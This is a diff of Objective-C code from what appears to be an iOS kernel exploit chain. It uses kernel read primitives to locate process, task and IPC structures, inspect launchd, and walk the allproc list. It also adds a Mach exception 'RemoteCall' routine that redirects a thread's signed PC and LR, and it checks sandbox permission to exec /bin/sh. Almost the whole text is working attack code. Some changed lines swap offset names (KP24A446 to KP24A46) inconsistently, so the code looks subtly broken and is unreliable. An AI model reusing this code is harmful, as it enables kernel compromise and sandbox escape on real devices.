@@ -47,6 +47,21 @@ typedef struct {
     kp_rc_thread_state64 threadState;
 } __attribute__((packed)) kp_rc_exc_reply;
 
+#if defined(__arm64__) || defined(__aarch64__)
+__attribute__((naked, noinline))
+static void KPS3ReturnTrap(void) {
+    __asm__ volatile(
+        "mov x9, #0x401\n"
+        "ldr x9, [x9]\n"
+        "brk #0\n");
+}
+#else
+static void KPS3ReturnTrap(void) {
+    volatile uint64_t *bad = (volatile uint64_t *)(uintptr_t)0x401;
+    *bad = 0;
+}
+#endif
+
 static uint64_t KPS3DecodeIPCTable39(uint64_t raw) {
     uint64_t value = raw & UINT64_C(0x7fffffffff);
     if (!(value & UINT64_C(0x4000000000))) {
@@ -90,10 +105,24 @@ static BOOL KPS3RunSelfExceptionRoundtrip(NSMutableString *report) {
         }
         void *getpidPtr = dlsym(RTLD_DEFAULT, "getpid");
         if (!getpidPtr) return NO;
+        _Static_assert(sizeof(arm_thread_state64_t) == sizeof(kp_rc_thread_state64),
+                       "unexpected ARM_THREAD_STATE64 layout");
         kp_rc_thread_state64 st = {0};
+        mach_msg_type_number_t stateCount = ARM_THREAD_STATE64_COUNT;
+        kr = thread_get_state(thread, ARM_THREAD_STATE64, (thread_state_t)&st, &stateCount);
+        if (kr != KERN_SUCCESS || stateCount != ARM_THREAD_STATE64_COUNT) {
+            [report appendFormat:@"  self_exc thread_get_state kr=0x%x count=%u\n", kr, stateCount];
+            return NO;
+        }
+        memset(st.__x, 0, sizeof(st.__x));
+        st.__fp = 0;
         st.__sp = (uint64_t)(uintptr_t)stack + 0x4000;
-        st.__pc = (uint64_t)(uintptr_t)getpidPtr;
-        st.__lr = 0x401;
+        arm_thread_state64_t signedState = {0};
+        memcpy(&signedState, &st, sizeof(st));
+        void (*trapFptr)(void) = KPS3ReturnTrap;
+        arm_thread_state64_set_pc_fptr(signedState, getpidPtr);
+        arm_thread_state64_set_lr_fptr(signedState, trapFptr);
+        memcpy(&st, &signedState, sizeof(st));
         kr = thread_set_state(thread, ARM_THREAD_STATE64, (thread_state_t)&st, ARM_THREAD_STATE64_COUNT);
         if (kr != KERN_SUCCESS) {
             [report appendFormat:@"  self_exc thread_set_state kr=0x%x\n", kr];
@@ -109,9 +138,12 @@ static BOOL KPS3RunSelfExceptionRoundtrip(NSMutableString *report) {
                       0x160, exPort, 3000, MACH_PORT_NULL);
         if (kr == KERN_SUCCESS) {
             uint64_t ret = exc.threadState.__x[0];
-            ok = (ret == (uint64_t)getpid());
-            [report appendFormat:@"  self_exc mach_msg PASS exc=0x%x x0=%llu expected=%d flags=0x%x\n",
-             exc.exception, (unsigned long long)ret, getpid(), exc.threadState.__flags];
+            ok = (exc.exception == EXC_BAD_ACCESS && ret == (uint64_t)getpid());
+            [report appendFormat:@"  self_exc mach_msg %@ exc=0x%x code1=0x%llx x0=%llu expected=%d flags=0x%x\n",
+             ok ? @"PASS" : @"FAIL", exc.exception,
+             (unsigned long long)exc.codeSecond, (unsigned long long)ret,
+             getpid(), exc.threadState.__flags];
+            thread_suspend(thread);
             uint8_t replyBuf[0x13c] = {0};
             kp_rc_exc_reply *reply = (kp_rc_exc_reply *)replyBuf;
             reply->Head.msgh_bits = MACH_MSGH_BITS(MACH_MSG_TYPE_MOVE_SEND_ONCE, 0);
@@ -128,7 +160,10 @@ static BOOL KPS3RunSelfExceptionRoundtrip(NSMutableString *report) {
             [report appendFormat:@"  self_exc mach_msg timeout/fail kr=0x%x\n", kr];
         }
     } @finally {
-        if (thread != MACH_PORT_NULL) thread_terminate(thread);
+        if (thread != MACH_PORT_NULL) {
+            thread_terminate(thread);
+            mach_port_deallocate(mach_task_self(), thread);
+        }
         mach_port_destruct(mach_task_self(), exPort, 0, 0);
         if (stack) free(stack);
     }
@@ -177,43 +212,51 @@ static BOOL KPS3RunSelfExceptionRoundtrip(NSMutableString *report) {
     [report appendFormat:@"Read transport: %@\n",
      bulkActive ? @"bulk_ack_cache (16B)" : @"sealed_read (ANE)"];
 
+    BOOL krwChainOK = NO;
+    uint64_t selfProc = 0, inlineTask = 0, procRO = 0, prTask = 0;
+    uint64_t rawMap = 0, rawItkSpace = 0, rawBsdInfoRO = 0;
+    uint32_t selfExcGuard = 0;
+    uint64_t itkSpace = 0, bsdInfoRO = 0, rawIsTable = 0, rawIsTask = 0, decodedTable = 0;
+    uint64_t taskPortKobj = 0, threadPortKobj = 0, selfThreadTro = 0, troTask = 0;
+    uint64_t selfThreadCpuData = 0;
+    uint32_t selfThreadAst = 0;
+    uint64_t launchdProc = 0, launchdTask = 0;
+    uint64_t launchdFirstThr = 0, launchdFirstTro = 0, launchdTroTask = 0;
+    uint32_t launchdExcGuard = 0;
+    NSUInteger walked = 0;
+    BOOL sawSelfInAllproc = NO;
+
     @try {
-        uint64_t selfProc = KPFindSelfProc24A446(slide, report);
+        selfProc = KPFindSelfProc24A446(slide, report);
         if (!selfProc) {
             [report appendString:@"WARN: self proc not found.\nVERDICT: SELF_PROC_NOT_FOUND\n"];
             return report;
         }
 
-        uint64_t inlineTask = selfProc + KP24A446ProcTaskOffset;
+        inlineTask = selfProc + KP24A446ProcTaskOffset;
         uint64_t rawProcRO = 0, rawPrTask = 0;
         KPRead64(selfProc + KP24A446ProcROOffset, &rawProcRO);
-        uint64_t procRO = KPStripKernelPtr39(rawProcRO);
+        procRO = KPStripKernelPtr39(rawProcRO);
         if (KPIsKernelPtr39(procRO)) {
             KPRead64(procRO + KP24A446ProcROTaskOffset, &rawPrTask);
         }
-        uint64_t prTask = KPStripKernelPtr39(rawPrTask);
+        prTask = KPStripKernelPtr39(rawPrTask);
 
-        uint64_t rawMap = 0, rawItkSpace = 0, rawBsdInfoRO = 0;
-        uint32_t selfExcGuard = 0;
         KPRead64(inlineTask + KP24A446TaskMapOffset, &rawMap);
         KPRead64(inlineTask + KP24A446TaskItkSpaceOffset, &rawItkSpace);
         KPRead64(inlineTask + KP24A446TaskBsdInfoROOffset, &rawBsdInfoRO);
         KPRead32(inlineTask + KP24A446TaskExcGuardOffset, &selfExcGuard);
 
-        uint64_t itkSpace = KPStripKernelPtr39(rawItkSpace);
-        uint64_t bsdInfoRO = KPStripKernelPtr39(rawBsdInfoRO);
+        itkSpace = KPStripKernelPtr39(rawItkSpace);
+        bsdInfoRO = KPStripKernelPtr39(rawBsdInfoRO);
 
-        uint64_t rawIsTable = 0, rawIsTask = 0;
         if (KPIsKernelPtr39(itkSpace)) {
             KPRead64(itkSpace + KP24A446IPCSpaceIsTableOffset, &rawIsTable);
             KPRead64(itkSpace + KP24A446IPCSpaceIsTaskOffset, &rawIsTask);
         }
-        uint64_t decodedTable = KPS3DecodeIPCTable39(rawIsTable);
+        decodedTable = KPS3DecodeIPCTable39(rawIsTable);
 
         // Verify self mach_task_self() and mach_thread_self() -> t_tro -> tro_task
-        uint64_t taskPortKobj = 0, threadPortKobj = 0, selfThreadTro = 0, troTask = 0;
-        uint64_t selfThreadCpuData = 0;
-        uint32_t selfThreadAst = 0;
         if (KPIsKernelPtr39(decodedTable)) {
             uint64_t taskEntry = decodedTable + ((uint64_t)mach_task_self() >> 8) * KP24A446IPCEntrySize;
             uint64_t rawTaskObj = 0;
@@ -241,7 +284,7 @@ static BOOL KPS3RunSelfExceptionRoundtrip(NSMutableString *report) {
                 uint64_t rawTro = 0, rawTroTask = 0, rawCpu = 0;
                 KPRead64(threadPortKobj + KP24A446ThreadCpuDataOffset, &rawCpu);
                 KPRead64(threadPortKobj + KP24A446ThreadTroOffset, &rawTro);
-                KPRead32(threadPortKobj + KP24A446ThreadAstOffset, &selfThreadAst);
+                KPRead32(threadPortKobj + KP24A46ThreadAstOffset, &selfThreadAst);
                 selfThreadCpuData = KPStripKernelPtr39(rawCpu);
                 selfThreadTro = KPStripKernelPtr39(rawTro);
                 if (KPIsKernelPtr39(selfThreadTro)) {
@@ -252,22 +295,20 @@ static BOOL KPS3RunSelfExceptionRoundtrip(NSMutableString *report) {
         }
 
         // Inspect launchd (pid 1) task + thread list head (read-only)
-        uint64_t launchdProc = KPS3FindProcByPid24A446(1, slide, report);
-        uint64_t launchdTask = launchdProc ? (launchdProc + KP24A446ProcTaskOffset) : 0;
-        uint64_t launchdFirstThr = 0, launchdFirstTro = 0, launchdTroTask = 0;
-        uint32_t launchdExcGuard = 0;
+        launchdProc = KPS3FindProcByPid24A446(1, slide, report);
+        launchdTask = launchdProc ? (launchdProc + KP24A446ProcTaskOffset) : 0;
         if (launchdTask) {
             uint64_t rawHead = 0;
-            KPRead64(launchdTask + KP24A446TaskThreadsOffset, &rawHead);
-            KPRead32(launchdTask + KP24A446TaskExcGuardOffset, &launchdExcGuard);
+            KPRead64(launchdTask + KP24A46TaskThreadsOffset, &rawHead);
+            KPRead32(launchdTask + KP24A46TaskExcGuardOffset, &launchdExcGuard);
             uint64_t head = KPStripKernelPtr39(rawHead);
-            if (KPIsKernelPtr39(head) && head != launchdTask + KP24A446TaskThreadsOffset) {
+            if (KPIsKernelPtr39(head) && head != launchdTask + KP24A46TaskThreadsOffset) {
                 launchdFirstThr = head;
                 uint64_t rawLTro = 0, rawLTask = 0;
-                KPRead64(launchdFirstThr + KP24A446ThreadTroOffset, &rawLTro);
+                KPRead64(launchdFirstThr + KP24A46ThreadTroOffset, &rawLTro);
                 launchdFirstTro = KPStripKernelPtr39(rawLTro);
                 if (KPIsKernelPtr39(launchdFirstTro)) {
-                    KPRead64(launchdFirstTro + KP24A446ThreadTroTaskOffset, &rawLTask);
+                    KPRead64(launchdFirstTro + KP24A46ThreadTroTaskOffset, &rawLTask);
                     launchdTroTask = KPStripKernelPtr39(rawLTask);
                 }
             }
@@ -275,9 +316,7 @@ static BOOL KPS3RunSelfExceptionRoundtrip(NSMutableString *report) {
 
         // Bounded allproc walk
         uint64_t curProc = 0;
-        KPRead64(KP24A446AllprocUnslid + slide, &curProc);
-        NSUInteger walked = 0;
-        BOOL sawSelfInAllproc = NO;
+        KPRead64(KP24A46AllprocUnslid + slide, &curProc);
         NSUInteger maxWalk = (krw_info().sourceGuardSize == 0 || bulkActive) ? 128 : 8;
         while (walked < maxWalk) {
             uint64_t p = KPStripKernelPtr39(curProc);
@@ -287,53 +326,54 @@ static BOOL KPS3RunSelfExceptionRoundtrip(NSMutableString *report) {
                 sawSelfInAllproc = YES;
             }
             uint64_t nextRaw = 0;
-            if (!KPRead64(p + KP24A446ProcListNextOffset, &nextRaw) || nextRaw == 0) break;
+            if (!KPRead64(p + KP24A46ProcListNextOffset, &nextRaw) || nextRaw == 0) break;
             curProc = nextRaw;
         }
 
-        // Public self-contained Mach exception roundtrip (RemoteCall mechanism check)
-        BOOL selfExcOK = KPS3RunSelfExceptionRoundtrip(report);
-        void *spawnSym = dlsym(RTLD_DEFAULT, "posix_spawn");
-        int sbFork = KPSandboxCheckSoft("process-fork", 0, "");
-        int sbExec = KPSandboxCheckSoft("process-exec", 1, "/bin/sh");
-
-        [report appendFormat:@"selfProc       = 0x%016llx\n", (unsigned long long)selfProc];
-        [report appendFormat:@"inline task    = 0x%016llx (pr_task match=%@ task_port_match=%@ exc_guard=0x%x)\n",
-         (unsigned long long)inlineTask,
-         (prTask == inlineTask) ? @"YES" : @"NO",
-         (taskPortKobj == inlineTask) ? @"YES" : @"NO",
-         selfExcGuard];
-        [report appendFormat:@"bsd_info_ro    = 0x%016llx (proc_ro match=%@)\n",
-         (unsigned long long)bsdInfoRO, (bsdInfoRO == procRO) ? @"YES" : @"NO"];
-        [report appendFormat:@"task.map       = 0x%016llx (raw=0x%016llx)\n",
-         (unsigned long long)KPStripKernelPtr39(rawMap), (unsigned long long)rawMap];
-        [report appendFormat:@"task.itk_space = 0x%016llx (is_table=0x%016llx decoded=0x%016llx is_task_match=%@)\n",
-         (unsigned long long)itkSpace,
-         (unsigned long long)KPStripKernelPtr39(rawIsTable),
-         (unsigned long long)decodedTable,
-         (KPStripKernelPtr39(rawIsTask) == inlineTask) ? @"YES" : @"NO"];
-        [report appendFormat:@"self thread    = 0x%016llx t_tro=0x%016llx tro_task_match=%@ cpu_data=0x%016llx ast=0x%x\n",
-         (unsigned long long)threadPortKobj, (unsigned long long)selfThreadTro,
-         (troTask == inlineTask) ? @"YES" : @"NO",
-         (unsigned long long)selfThreadCpuData, selfThreadAst];
-        [report appendFormat:@"launchd(pid=1) = proc=0x%016llx task=0x%016llx exc_guard=0x%x first_thr=0x%016llx tro_task_match=%@\n",
-         (unsigned long long)launchdProc, (unsigned long long)launchdTask,
-         launchdExcGuard, (unsigned long long)launchdFirstThr,
-         (launchdTroTask == launchdTask && launchdTask != 0) ? @"YES" : @"NO"];
-        [report appendFormat:@"allproc walk   = %lu procs inspected (saw_self=%@)\n",
-         (unsigned long)walked, sawSelfInAllproc ? @"YES" : @"NO"];
-        [report appendFormat:@"posix_spawn    = %p | sandbox process-fork=%d process-exec(/bin/sh)=%d\n",
-         spawnSym, sbFork, sbExec];
-
-        BOOL ok = (prTask == inlineTask) && (bsdInfoRO == procRO) &&
-                  (KPStripKernelPtr39(rawIsTask) == inlineTask) &&
-                  (taskPortKobj == inlineTask) && (troTask == inlineTask) &&
-                  (launchdTroTask == launchdTask && launchdTask != 0) &&
-                  selfExcOK && (spawnSym != NULL);
-        [report appendFormat:@"\nVERDICT: %@\n", ok ? @"REMOTECALL_CHAIN_VERIFIED" : @"REMOTECALL_CHAIN_PARTIAL"];
+        krwChainOK = (prTask == inlineTask) && (bsdInfoRO == procRO) &&
+                     (KPStripKernelPtr39(rawIsTask) == inlineTask) &&
+                     (taskPortKobj == inlineTask) && (troTask == inlineTask) &&
+                     (launchdTroTask == launchdTask && launchdTask != 0);
     } @finally {
         KPS3EndBulkSession(bulkActive, report);
     }
+
+    // Run public Mach exception roundtrip after bulk session teardown so kernel cache state is already restored.
+    BOOL selfExcOK = KPS3RunSelfExceptionRoundtrip(report);
+    void *spawnSym = dlsym(RTLD_DEFAULT, "posix_spawn");
+    int sbFork = KPSandboxCheckSoft("process-fork", 0, "");
+    int sbExec = KPSandboxCheckSoft("process-exec", 1, "/bin/sh");
+
+    [report appendFormat:@"selfProc       = 0x%016llx\n", (unsigned long long)selfProc];
+    [report appendFormat:@"inline task    = 0x%016llx (pr_task match=%@ task_port_match=%@ exc_guard=0x%x)\n",
+     (unsigned long long)inlineTask,
+     (prTask == inlineTask) ? @"YES" : @"NO",
+     (taskPortKobj == inlineTask) ? @"YES" : @"NO",
+     selfExcGuard];
+    [report appendFormat:@"bsd_info_ro    = 0x%016llx (proc_ro match=%@)\n",
+     (unsigned long long)bsdInfoRO, (bsdInfoRO == procRO) ? @"YES" : @"NO"];
+    [report appendFormat:@"task.map       = 0x%016llx (raw=0x%016llx)\n",
+     (unsigned long long)KPStripKernelPtr39(rawMap), (unsigned long long)rawMap];
+    [report appendFormat:@"task.itk_space = 0x%016llx (is_table=0x%016llx decoded=0x%016llx is_task_match=%@)\n",
+     (unsigned long long)itkSpace,
+     (unsigned long long)KPStripKernelPtr39(rawIsTable),
+     (unsigned long long)decodedTable,
+     (KPStripKernelPtr39(rawIsTask) == inlineTask) ? @"YES" : @"NO"];
+    [report appendFormat:@"self thread    = 0x%016llx t_tro=0x%016llx tro_task_match=%@ cpu_data=0x%016llx ast=0x%x\n",
+     (unsigned long long)threadPortKobj, (unsigned long long)selfThreadTro,
+     (troTask == inlineTask) ? @"YES" : @"NO",
+     (unsigned long long)selfThreadCpuData, selfThreadAst];
+    [report appendFormat:@"launchd(pid=1) = proc=0x%016llx task=0x%016llx exc_guard=0x%x first_thr=0x%016llx tro_task_match=%@\n",
+     (unsigned long long)launchdProc, (unsigned long long)launchdTask,
+     launchdExcGuard, (unsigned long long)launchdFirstThr,
+     (launchdTroTask == launchdTask && launchdTask != 0) ? @"YES" : @"NO"];
+    [report appendFormat:@"allproc walk   = %lu procs inspected (saw_self=%@)\n",
+     (unsigned long)walked, sawSelfInAllproc ? @"YES" : @"NO"];
+    [report appendFormat:@"posix_spawn    = %p | sandbox process-fork=%d process-exec(/bin/sh)=%d\n",
+     spawnSym, sbFork, sbExec];
+
+    BOOL ok = krwChainOK && selfExcOK && (spawnSym != NULL);
+    [report appendFormat:@"\nVERDICT: %@\n", ok ? @"REMOTECALL_CHAIN_VERIFIED" : @"REMOTECALL_CHAIN_PARTIAL"];
     return report;
 }
 
